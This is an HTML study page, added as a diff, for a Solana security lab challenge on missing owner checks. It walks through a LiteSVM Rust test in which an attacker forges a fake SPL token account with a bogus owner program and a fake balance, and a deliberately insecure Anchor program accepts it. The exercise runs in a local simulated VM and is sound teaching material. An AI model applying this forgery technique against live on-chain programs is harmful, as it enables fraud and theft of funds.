@@ -1,0 +1,611 @@
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sealevel Lab // Challenge 02: Owner Checks</title>
+
+  <!-- Typography: Inter for clean UI, Fira Code for syntax-highlighted Rust -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <!-- Tailwind CSS CDN for responsive utility styling -->
+  <script src="https://cdn.tailwindcss.com"></script>
+
+  <!-- Prism.js for clean Rust syntax highlighting -->
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism-tomorrow.min.css" rel="stylesheet" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-rust.min.js"></script>
+
+  <!-- Lucide Icons for crisp vector UI controls -->
+  <script src="https://unpkg.com/lucide@latest"></script>
+
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'system-ui', 'sans-serif'],
+            mono: ['Fira Code', 'monospace'],
+          },
+          colors: {
+            obsidian: '#0B0F17',
+            surface: '#131A26',
+            surfaceHover: '#192232',
+            borderSubtle: '#222D40',
+            solanaMint: '#14F195',
+            solanaPurple: '#9945FF',
+          },
+        },
+      },
+    };
+  </script>
+
+  <style>
+    /* Custom scrollbar & smooth transitions */
+    body {
+      background-color: #0B0F17;
+      color: #E2E8F0;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    /* Override Prism default background so it blends seamlessly into our cards */
+    pre[class*="language-"],
+    code[class*="language-"] {
+      background: #080B11 !important;
+      font-family: 'Fira Code', monospace !important;
+      font-size: 0.85rem !important;
+      line-height: 1.6 !important;
+      margin: 0 !important;
+      text-shadow: none !important;
+    }
+
+    /* Smooth accordion reveal */
+    .code-drawer {
+      display: grid;
+      grid-template-rows: 0fr;
+      transition: grid-template-rows 0.25s cubic-bezier(0.4, 0, 0.2, 1);
+    }
+    .code-drawer.open {
+      grid-template-rows: 1fr;
+    }
+    .code-drawer-inner {
+      overflow: hidden;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col selection:bg-solanaPurple/30 selection:text-solanaMint">
+
+  <!-- =====================================================================
+       TOP STICKY NAVIGATION & PROGRESS BAR
+       ===================================================================== -->
+  <header class="sticky top-0 z-30 backdrop-blur-md bg-obsidian/85 border-b border-borderSubtle">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 py-3.5 flex flex-wrap items-center justify-between gap-3">
+      <!-- Brand / Challenge Badge -->
+      <div class="flex items-center gap-3">
+        <div class="w-9 h-9 rounded-lg bg-gradient-to-br from-solanaPurple/25 to-solanaMint/20 border border-solanaMint/30 flex items-center justify-center text-solanaMint font-mono font-semibold text-sm">
+          02
+        </div>
+        <div>
+          <div class="flex items-center gap-2">
+            <h1 class="text-base sm:text-lg font-bold tracking-tight text-white">
+              Owner Checks
+            </h1>
+            <span class="hidden sm:inline-flex items-center px-2 py-0.5 rounded text-[11px] font-mono bg-solanaPurple/15 text-solanaPurple border border-solanaPurple/30">
+              LiteSVM 0.11
+            </span>
+          </div>
+          <p class="text-xs text-slate-400 font-mono">tests/challenge_2_owner_checks.rs</p>
+        </div>
+      </div>
+
+      <!-- Global Controls: Toggle All & Full Source View -->
+      <div class="flex items-center gap-2">
+        <button
+          id="toggleAllBtn"
+          onclick="toggleAllSteps()"
+          class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-surface hover:bg-surfaceHover text-slate-200 border border-borderSubtle transition cursor-pointer"
+        >
+          <i data-lucide="eye" class="w-3.5 h-3.5 text-solanaMint"></i>
+          <span id="toggleAllLabel">Reveal All</span>
+        </button>
+
+        <button
+          onclick="openFullCodeModal()"
+          class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-solanaMint/10 hover:bg-solanaMint/20 text-solanaMint border border-solanaMint/30 transition cursor-pointer"
+        >
+          <i data-lucide="file-code-2" class="w-3.5 h-3.5"></i>
+          <span>Full File</span>
+        </button>
+      </div>
+    </div>
+
+    <!-- Thin Interactive Recall Progress Bar -->
+    <div class="w-full h-1 bg-surface">
+      <div
+        id="progressBar"
+        class="h-full bg-gradient-to-r from-solanaPurple to-solanaMint transition-all duration-300"
+        style="width: 0%"
+      ></div>
+    </div>
+  </header>
+
+  <!-- =====================================================================
+       MAIN CONTENT CONTAINER
+       ===================================================================== -->
+  <main class="flex-1 max-w-4xl w-full mx-auto px-4 sm:px-6 py-6 sm:py-8 space-y-6">
+
+    <!-- Brief Architectural Overview Card -->
+    <section class="rounded-xl bg-surface/80 border border-borderSubtle p-4 sm:p-5 flex flex-col sm:flex-row sm:items-center justify-between gap-4">
+      <div class="space-y-1">
+        <div class="flex items-center gap-2 text-xs font-mono uppercase tracking-wider text-solanaMint">
+          <i data-lucide="shield-alert" class="w-3.5 h-3.5"></i>
+          <span>Vulnerability Vector</span>
+        </div>
+        <p class="text-sm text-slate-300 leading-relaxed">
+          <code class="text-xs font-mono px-1.5 py-0.5 rounded bg-obsidian text-solanaPurple border border-borderSubtle">LogMessage</code>
+          accepts a raw <code class="text-xs font-mono text-slate-200">AccountInfo</code> instead of
+          <code class="text-xs font-mono text-slate-200">Account&lt;'info, TokenAccount&gt;</code>.
+          It checks internal <code class="text-xs font-mono text-slate-200">token.owner == authority</code>, but never verifies that
+          <code class="text-xs font-mono text-solanaMint">Account.owner == Tokenkeg...</code> on the ledger.
+        </p>
+      </div>
+
+      <!-- Recall Counter Pill -->
+      <div class="shrink-0 flex sm:flex-col items-center sm:items-end justify-between border-t sm:border-t-0 pt-3 sm:pt-0 border-borderSubtle">
+        <span class="text-[11px] font-mono uppercase tracking-wider text-slate-400">Steps Revealed</span>
+        <span id="progressCounter" class="text-lg font-mono font-bold text-white">0 / 16</span>
+      </div>
+    </section>
+
+    <!-- CLI Run Command Banner -->
+    <div class="rounded-xl bg-[#080B11] border border-borderSubtle px-4 py-3 flex items-center justify-between gap-3">
+      <div class="flex items-center gap-2.5 overflow-x-auto">
+        <span class="text-solanaMint font-mono text-xs select-none">$</span>
+        <code id="cliCommand" class="font-mono text-xs sm:text-sm text-slate-200 whitespace-nowrap">
+          cargo test --test challenge_2_owner_checks -- --nocapture
+        </code>
+      </div>
+      <button
+        onclick="copyText('cargo test --test challenge_2_owner_checks -- --nocapture', this)"
+        class="shrink-0 inline-flex items-center gap-1.5 px-2.5 py-1 rounded-md text-xs font-mono text-slate-400 hover:text-white hover:bg-surface transition cursor-pointer"
+        title="Copy test command"
+      >
+        <i data-lucide="copy" class="w-3.5 h-3.5"></i>
+        <span>Copy</span>
+      </button>
+    </div>
+
+    <!-- ===================================================================
+         DYNAMIC STEP CARDS CONTAINER (Populated by CHALLENGE_STEPS array)
+         =================================================================== -->
+    <section id="stepsContainer" class="space-y-3"></section>
+
+    <!-- Footer Note for Extensibility -->
+    <footer class="pt-4 pb-8 text-center text-xs text-slate-500 font-mono">
+      Tip: Click any step prompt to practice writing the Rust code from memory, then expand to verify.
+    </footer>
+  </main>
+
+  <!-- =====================================================================
+       FULL COMPILED FILE MODAL (View/Copy Complete challenge_2_owner_checks.rs)
+       ===================================================================== -->
+  <div
+    id="fullCodeModal"
+    class="fixed inset-0 z-50 hidden items-center justify-center bg-black/75 backdrop-blur-sm p-4"
+    onclick="if(event.target === this) closeFullCodeModal()"
+  >
+    <div class="bg-surface border border-borderSubtle rounded-2xl max-w-3xl w-full max-h-[85vh] flex flex-col shadow-2xl overflow-hidden">
+      <div class="px-5 py-3.5 border-b border-borderSubtle flex items-center justify-between">
+        <div class="flex items-center gap-2">
+          <i data-lucide="file-code" class="w-4 h-4 text-solanaMint"></i>
+          <span class="font-mono text-sm font-semibold text-white">tests/challenge_2_owner_checks.rs</span>
+        </div>
+        <div class="flex items-center gap-2">
+          <button
+            onclick="copyFullCode(this)"
+            class="inline-flex items-center gap-1.5 px-3 py-1 rounded-lg text-xs font-mono bg-solanaMint/15 text-solanaMint hover:bg-solanaMint/25 border border-solanaMint/30 transition cursor-pointer"
+          >
+            <i data-lucide="copy" class="w-3.5 h-3.5"></i>
+            <span>Copy Full File</span>
+          </button>
+          <button
+            onclick="closeFullCodeModal()"
+            class="p-1.5 rounded-lg text-slate-400 hover:text-white hover:bg-surfaceHover transition cursor-pointer"
+          >
+            <i data-lucide="x" class="w-4 h-4"></i>
+          </button>
+        </div>
+      </div>
+
+      <div class="overflow-y-auto p-4 bg-[#080B11]">
+        <pre><code id="fullCodeBlock" class="language-rust"></code></pre>
+      </div>
+    </div>
+  </div>
+
+  <!-- =====================================================================
+       APPLICATION DATA & LOGIC
+       HOW TO EXTEND:
+       To add more detail, notes, or new steps later, simply edit or append
+       objects inside the `CHALLENGE_STEPS` array below. Each object supports:
+         - id:       Step number or badge label
+         - phase:    Logical grouping tag ("Setup", "State Forgery", "Execution", "Assert")
+         - prompt:   Your concise pseudocode mental cue (always visible)
+         - detail:   Optional extra architectural note (shown when expanded)
+         - code:     Exact Rust code snippet for this step
+       ===================================================================== -->
+  <script>
+    const CHALLENGE_STEPS = [
+      {
+        id: "00",
+        phase: "Imports",
+        prompt: "Import LiteSVM, raw Account, Address, Instruction/AccountMeta, Keypair/Signer, Transaction, and FromStr",
+        detail: "Imports the in-process Solana VM and modular Solana SDK v3/v4 crates needed to forge accounts and sign transactions.",
+        code: `use litesvm::LiteSVM;
+use solana_account::Account;
+use solana_address::Address;
+use solana_instruction::{AccountMeta, Instruction};
+use solana_keypair::Keypair;
+use solana_signer::Signer;
+use solana_transaction::Transaction;
+use std::str::FromStr;`
+      },
+      {
+        id: "01",
+        phase: "Setup",
+        prompt: "Declare the #[test] function signature and create a mutable LiteSVM instance",
+        detail: "LiteSVM::new() spins up an isolated, in-memory Solana ledger and SBF runtime without needing a local validator.",
+        code: `#[test]
+fn test_owner_checks_exploit() {
+    let mut svm = LiteSVM::new();`
+      },
+      {
+        id: "02",
+        phase: "Setup",
+        prompt: "Read the compiled owner_checks_insecure.so binary from disk into program_bytes",
+        detail: "Path is relative to tests/ where Cargo executes integration tests.",
+        code: `    let program_bytes = std::fs::read(
+        "../programs/2-owner-checks/insecure/target/deploy/owner_checks_insecure.so",
+    )
+    .expect("Failed to read .so file from disk");`
+      },
+      {
+        id: "03",
+        phase: "Setup",
+        prompt: "Define program_id from the vulnerable program's declare_id! string and unwrap it",
+        detail: "Anchor's #[program] entrypoint verifies that the invoked program address matches this hardcoded Base58 ID.",
+        code: `    let program_id = Address::from_str("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS").unwrap();`
+      },
+      {
+        id: "04",
+        phase: "Setup",
+        prompt: "Load the compiled .so binary into LiteSVM as an executable program account",
+        detail: "add_program() sets executable: true and assigns the BPF Loader as owner so the runtime executes its bytes as SBF machine code.",
+        code: `    svm.add_program(program_id, &program_bytes)
+        .expect("Failed to load program into LiteSVM");`
+      },
+      {
+        id: "05",
+        phase: "Actors",
+        prompt: "Generate the attacker Keypair, a dummy mint Address, and the fake_token_account Address",
+        detail: "Notice we do NOT need a victim keypair here—unlike Challenge 01, our forged token account will list attacker as its internal authority.",
+        code: `    let attacker = Keypair::new();
+    let mint = Address::new_unique();
+    let fake_token_account = Address::new_unique();`
+      },
+      {
+        id: "06",
+        phase: "Actors",
+        prompt: "Airdrop 1 SOL (1_000_000_000 lamports) to attacker so they can sign and pay tx fees",
+        detail: "In Solana, the transaction fee payer must always sign the transaction and hold enough lamports for signature verification fees.",
+        code: `    svm.airdrop(&attacker.pubkey(), 1_000_000_000).unwrap();`
+      },
+      {
+        id: "07",
+        phase: "State Forgery",
+        prompt: "Pack 165-byte token_data buffer: mint (0..32), attacker as internal owner (32..64), balance (64..72), and Initialized state (108)",
+        detail: "Bytes 32..64 MUST match attacker.pubkey() because Challenge 02 DOES check authority.key == &token.owner. Bytes 109..165 stay 0 (COption::None).",
+        code: `    let mut token_data = vec![0u8; 165];
+    token_data[0..32].copy_from_slice(mint.as_ref());
+    token_data[32..64].copy_from_slice(attacker.pubkey().as_ref());
+    token_data[64..72].copy_from_slice(&999_999_999u64.to_le_bytes());
+    token_data[108] = 1;`
+      },
+      {
+        id: "08",
+        phase: "State Forgery",
+        prompt: "Create a bogus fake_program_owner address (NOT the real SPL Token Program)",
+        detail: "On mainnet/devnet, an attacker deploys a dummy program (or uses System Program) to write arbitrary 165-byte data into an account it owns.",
+        code: `    let fake_program_owner = Address::new_unique();`
+      },
+      {
+        id: "09",
+        phase: "State Forgery",
+        prompt: "Inject fake_token_account into LiteSVM's ledger owned by fake_program_owner",
+        detail: "The Core Bug: LogMessage takes raw AccountInfo<'info>, so Anchor never verifies Account.owner == TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA.",
+        code: `    svm.set_account(
+        fake_token_account,
+        Account {
+            lamports: 1_000_000_000,
+            data: token_data,
+            owner: fake_program_owner,
+            executable: false,
+            rent_epoch: 0,
+        },
+    )
+    .expect("Failed to inject fake token account");`
+      },
+      {
+        id: "10",
+        phase: "Instruction",
+        prompt: "Build AccountMeta list: index 0 = fake_token_account (readonly), index 1 = attacker (readonly + signer)",
+        detail: "Matches the exact field order in LogMessage<'info>: `token` first, `authority` second.",
+        code: `    let accounts = vec![
+        AccountMeta::new_readonly(fake_token_account, false),
+        AccountMeta::new_readonly(attacker.pubkey(), true),
+    ];`
+      },
+      {
+        id: "11",
+        phase: "Instruction",
+        prompt: "Define the 8-byte Anchor discriminator pointing to global:log_message",
+        detail: "First 8 bytes of SHA-256(\"global:log_message\") used by Anchor's dispatcher to route the instruction.",
+        code: `    let discriminator = vec![0x94, 0x04, 0x2c, 0x22, 0xca, 0x05, 0x53, 0x73];`
+      },
+      {
+        id: "12",
+        phase: "Instruction",
+        prompt: "Package program_id, ordered accounts, and 8-byte discriminator into a single Instruction",
+        detail: "Assembles the complete instruction payload ready to be wrapped in a signed transaction.",
+        code: `    let instruction = Instruction {
+        program_id,
+        accounts,
+        data: discriminator,
+    };`
+      },
+      {
+        id: "13",
+        phase: "Execution",
+        prompt: "Fetch the latest simulated blockhash from LiteSVM",
+        detail: "Every Solana transaction requires a recent blockhash to prevent replay attacks.",
+        code: `    let blockhash = svm.latest_blockhash();`
+      },
+      {
+        id: "14",
+        phase: "Execution",
+        prompt: "Assemble and sign the transaction with attacker as both fee payer and signer",
+        detail: "Produces a valid Ed25519 signature for attacker so both fee payment and Anchor's Signer<'info> check succeed.",
+        code: `    let tx = Transaction::new_signed_with_payer(
+        &[instruction],
+        Some(&attacker.pubkey()),
+        &[&attacker],
+        blockhash,
+    );`
+      },
+      {
+        id: "15",
+        phase: "Execution",
+        prompt: "Submit the signed transaction into LiteSVM's runtime",
+        detail: "Executes the SBF program and returns Ok(TransactionMetadata) or Err(FailedTransactionMetadata).",
+        code: `    let result = svm.send_transaction(tx);`
+      },
+      {
+        id: "16",
+        phase: "Assert",
+        prompt: "Assert tx succeeded, print logs, and verify the forged 999999999 balance was logged",
+        detail: "Confirms the program unpacked our non-SPL-owned account without throwing AccountOwnedByWrongProgram.",
+        code: `    assert!(
+        result.is_ok(),
+        "Exploit transaction failed: {:?}",
+        result.err()
+    );
+
+    let logs = result.unwrap().logs;
+    println!("Transaction logs:\\n{:#?}", logs);
+
+    let expected_log = "Program log: Your account balance is: 999999999";
+    assert!(
+        logs.iter().any(|log| log.contains(expected_log)),
+        "Expected log '{}' not found in transaction logs: {:#?}",
+        expected_log,
+        logs
+    );
+}`
+      }
+    ];
+
+    // Track which cards are currently expanded
+    const openStates = new Set();
+
+    // Render all step cards on page load
+    function renderSteps() {
+      const container = document.getElementById('stepsContainer');
+      container.innerHTML = '';
+
+      CHALLENGE_STEPS.forEach((step, idx) => {
+        const isOpen = openStates.has(idx);
+
+        // Color-code phase badges subtly for quick visual scanning
+        const phaseColors = {
+          Imports: 'text-slate-300 bg-slate-800/80 border-slate-700',
+          Setup: 'text-sky-300 bg-sky-950/60 border-sky-800/60',
+          Actors: 'text-amber-300 bg-amber-950/60 border-amber-800/60',
+          'State Forgery': 'text-rose-300 bg-rose-950/60 border-rose-800/60',
+          Instruction: 'text-purple-300 bg-purple-950/60 border-purple-800/60',
+          Execution: 'text-emerald-300 bg-emerald-950/60 border-emerald-800/60',
+          Assert: 'text-solanaMint bg-solanaMint/10 border-solanaMint/30',
+        };
+        const badgeStyle = phaseColors[step.phase] || phaseColors.Imports;
+
+        const card = document.createElement('article');
+        card.className =
+          'rounded-xl bg-surface border border-borderSubtle hover:border-slate-600/80 transition overflow-hidden';
+
+        card.innerHTML = `
+          <!-- Clickable Prompt Header (Always Visible for Practice) -->
+          <button
+            type="button"
+            onclick="toggleStep(${idx})"
+            aria-expanded="${isOpen}"
+            class="w-full text-left px-4 py-3.5 flex items-start justify-between gap-3 hover:bg-surfaceHover/60 transition cursor-pointer"
+          >
+            <div class="flex items-start gap-3 min-w-0">
+              <span class="shrink-0 mt-0.5 font-mono text-xs font-semibold text-slate-400">
+                ${step.id}
+              </span>
+              <div class="space-y-1.5 min-w-0">
+                <div class="flex flex-wrap items-center gap-2">
+                  <span class="inline-flex items-center px-2 py-0.5 rounded text-[10px] font-mono uppercase tracking-wider border ${badgeStyle}">
+                    ${step.phase}
+                  </span>
+                </div>
+                <p class="text-sm sm:text-[15px] font-medium text-slate-100 leading-snug">
+                  ${escapeHtml(step.prompt)}
+                </p>
+              </div>
+            </div>
+
+            <div class="shrink-0 mt-1 flex items-center gap-1.5 text-xs font-mono text-slate-400">
+              <span class="hidden sm:inline">${isOpen ? 'Hide' : 'Code'}</span>
+              <i data-lucide="chevron-down" class="w-4 h-4 transition-transform duration-200 ${isOpen ? 'rotate-180 text-solanaMint' : ''}"></i>
+            </div>
+          </button>
+
+          <!-- Collapsible Rust Code & Explanation Drawer -->
+          <div id="drawer-${idx}" class="code-drawer ${isOpen ? 'open' : ''}">
+            <div class="code-drawer-inner">
+              <div class="border-t border-borderSubtle bg-[#080B11]">
+                ${
+                  step.detail
+                    ? `<div class="px-4 py-2.5 bg-obsidian/90 border-b border-borderSubtle/70 flex items-start justify-between gap-3">
+                         <p class="text-xs text-slate-400 leading-relaxed">${escapeHtml(step.detail)}</p>
+                         <button
+                           type="button"
+                           onclick="copyStepCode(${idx}, this)"
+                           class="shrink-0 inline-flex items-center gap-1 px-2 py-1 rounded text-[11px] font-mono text-slate-400 hover:text-solanaMint hover:bg-surface transition cursor-pointer"
+                         >
+                           <i data-lucide="copy" class="w-3 h-3"></i>
+                           <span>Copy</span>
+                         </button>
+                       </div>`
+                    : ''
+                }
+                <div class="p-4 overflow-x-auto">
+                  <pre><code class="language-rust">${escapeHtml(step.code)}</code></pre>
+                </div>
+              </div>
+            </div>
+          </div>
+        `;
+
+        container.appendChild(card);
+      });
+
+      // Re-initialize Lucide icons and Prism syntax highlighting
+      lucide.createIcons();
+      Prism.highlightAll();
+      updateProgress();
+    }
+
+    // Toggle an individual card open or closed
+    function toggleStep(idx) {
+      if (openStates.has(idx)) {
+        openStates.delete(idx);
+      } else {
+        openStates.add(idx);
+      }
+      renderSteps();
+    }
+
+    // Expand or collapse all cards at once
+    function toggleAllSteps() {
+      if (openStates.size === CHALLENGE_STEPS.length) {
+        openStates.clear();
+      } else {
+        CHALLENGE_STEPS.forEach((_, idx) => openStates.add(idx));
+      }
+      renderSteps();
+    }
+
+    // Update top progress bar and counter
+    function updateProgress() {
+      const total = CHALLENGE_STEPS.length;
+      const revealed = openStates.size;
+      const pct = Math.round((revealed / total) * 100);
+
+      document.getElementById('progressBar').style.width = `${pct}%`;
+      document.getElementById('progressCounter').textContent = `${revealed} / ${total}`;
+
+      const toggleLabel = document.getElementById('toggleAllLabel');
+      toggleLabel.textContent = revealed === total ? 'Collapse All' : 'Reveal All';
+    }
+
+    // Assemble full Rust file from all steps
+    function getFullRustFile() {
+      const body = CHALLENGE_STEPS.map((s) => s.code).join('\n\n');
+      return `${body}\n\n// Run: cargo test --test challenge_2_owner_checks -- --nocapture\n`;
+    }
+
+    // Open full-file modal
+    function openFullCodeModal() {
+      const modal = document.getElementById('fullCodeModal');
+      const codeBlock = document.getElementById('fullCodeBlock');
+      codeBlock.textContent = getFullRustFile();
+      Prism.highlightElement(codeBlock);
+      modal.classList.remove('hidden');
+      modal.classList.add('flex');
+      lucide.createIcons();
+    }
+
+    function closeFullCodeModal() {
+      const modal = document.getElementById('fullCodeModal');
+      modal.classList.add('hidden');
+      modal.classList.remove('flex');
+    }
+
+    // Clipboard helpers with visual confirmation
+    function copyStepCode(idx, btn) {
+      copyText(CHALLENGE_STEPS[idx].code, btn);
+    }
+
+    function copyFullCode(btn) {
+      copyText(getFullRustFile(), btn);
+    }
+
+    function copyText(text, btn) {
+      navigator.clipboard.writeText(text).then(() => {
+        const span = btn.querySelector('span');
+        if (!span) return;
+        const original = span.textContent;
+        span.textContent = 'Copied!';
+        btn.classList.add('text-solanaMint');
+        setTimeout(() => {
+          span.textContent = original;
+          btn.classList.remove('text-solanaMint');
+        }, 1500);
+      });
+    }
+
+    // Prevent HTML injection inside code blocks
+    function escapeHtml(str) {
+      return str
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#039;');
+    }
+
+    // Keyboard shortcut: Escape closes the Full File modal
+    document.addEventListener('keydown', (e) => {
+      if (e.key === 'Escape') closeFullCodeModal();
+    });
+
+    // Initial render
+    renderSteps();
+  </script>
+</body>
+</html>
